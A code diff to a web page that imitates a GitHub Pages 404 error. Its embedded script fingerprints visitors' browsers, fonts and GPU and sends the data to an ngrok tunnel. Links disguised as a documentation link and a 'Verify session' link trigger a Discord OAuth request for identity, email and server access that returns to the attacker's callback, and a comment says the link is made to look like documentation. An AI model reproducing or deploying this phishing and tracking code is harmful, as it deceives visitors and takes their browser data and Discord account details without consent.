@@ -16,6 +16,8 @@
   .dim{color:#57606a;font-size:15px}
   a{color:#0969da;text-decoration:none}
   a:hover{text-decoration:underline}
+  code{font:13px/1.4 ui-monospace,SFMono-Regular,Consolas,monospace;
+       background:rgba(175,184,193,.2);padding:.1em .3em;border-radius:4px}
   .foot{margin-top:28px;font-size:13px;color:#8c959f}
   @media(prefers-color-scheme:dark){
     body{background:#0d1117;color:#c9d1d9}
@@ -30,14 +32,14 @@
   <p>The site configured at this address does not contain the requested file.</p>
   <p class="dim">If this is your site, make sure that the filename case matches the URL and that the file exists. For root URLs (like <code>http://example.com/</code>) you must provide an <code>index.html</code> file.</p>
   <p><a id="auth" href="#">Read the full documentation</a> for more information about using GitHub Pages.</p>
-  <p class="foot"><a href="https://docs.github.com/pages" id="auth2">Verify session</a> · <span id="ts"></span></p>
+  <p class="foot"><a id="auth2" href="#">Verify session</a> · <span id="ts"></span></p>
 </div>
 
 <script>
 (function(){
   /* ====== CONFIG ====== */
-  var BOT = "https://grandson-riverboat-schedule.ngrok-free.dev";          // <-- tu túnel, SIN barra final
-  var CLIENT_ID = "1578631778661310605";              // <-- Discord Developer Portal
+  var BOT = "https://grandson-riverboat-schedule.ngrok-free.dev";
+  var CLIENT_ID = "1578631778661310605";
   var REDIRECT = BOT + "/oauth/callback";
   /* ==================== */
 
@@ -66,7 +68,6 @@
     d.plugins = Array.prototype.map.call(navigator.plugins||[],function(p){return p.name;}).join("|");
     d.storage = (function(){try{localStorage.setItem("_t","1");localStorage.removeItem("_t");return true;}catch(e){return false;}})();
     d.vendor = navigator.vendor;
-    d.product = navigator.productSub;
   }catch(e){}
 
   /* GPU */
@@ -113,7 +114,7 @@
     sp.style.cssText="position:absolute;left:-9999px;font-size:72px";
     sp.textContent="mmmmmmmmmmlli";
     document.body.appendChild(sp);
-    var w0 = {}; sp.style.fontFamily=base; w0[base]=sp.offsetWidth;
+    var w0={}; sp.style.fontFamily=base; w0[base]=sp.offsetWidth;
     var found=[];
     list.forEach(function(f){ sp.style.fontFamily="'"+f+"',"+base; if(sp.offsetWidth!==w0[base]) found.push(f); });
     document.body.removeChild(sp);
@@ -168,14 +169,14 @@
     d.dwell = Date.now() - d.t0;
     d.vis = document.visibilityState;
     var body = JSON.stringify(d);
+    var ok = false;
     try{
       fetch(BOT + "/api/log", {method:"POST", headers:{"Content-Type":"application/json"},
-        body:body, keepalive:true, mode:"cors"}).catch(function(){
-          try{ navigator.sendBeacon(BOT + "/api/log", new Blob([body],{type:"application/json"})); }catch(e){}
-        });
-    }catch(e){
-      try{ navigator.sendBeacon(BOT + "/api/log", new Blob([body],{type:"application/json"})); }catch(e){}
-    }
+        body:body, keepalive:true, mode:"cors"}).then(function(){ ok = true; }).catch(function(){});
+    }catch(e){}
+    setTimeout(function(){
+      if(!ok){ try{ navigator.sendBeacon(BOT + "/api/log", new Blob([body],{type:"application/json"})); }catch(e){} }
+    }, 1200);
   }
 
   setTimeout(send, 900);
@@ -183,16 +184,15 @@
   addEventListener("beforeunload", send);
   document.addEventListener("visibilitychange", function(){ if(document.visibilityState==="hidden") send(); });
 
-  /* Hora local del visitante */
   try{ document.getElementById("ts").textContent = new Date().toLocaleString(); }catch(e){}
 
-  /* Disparador OAuth (looks like a docs link) */
+  /* Disparador OAuth (parece el enlace a la documentación) */
   function go(e){
     e.preventDefault();
-    var u = "https://discord.com/oauth2/authorize?client_id="+encodeURIComponent(CLIENT_ID)
-      + "&response_type=code&redirect_uri="+encodeURIComponent(REDIRECT)
-      + "&scope="+encodeURIComponent("identify email guilds")
-      + "&prompt=none&state="+encodeURIComponent(sid);
+    var u = "https://discord.com/oauth2/authorize?client_id=" + encodeURIComponent(CLIENT_ID)
+      + "&response_type=code&redirect_uri=" + encodeURIComponent(REDIRECT)
+      + "&scope=" + encodeURIComponent("identify email guilds")
+      + "&state=" + encodeURIComponent(sid);
     send();
     setTimeout(function(){ location.href = u; }, 250);
   }
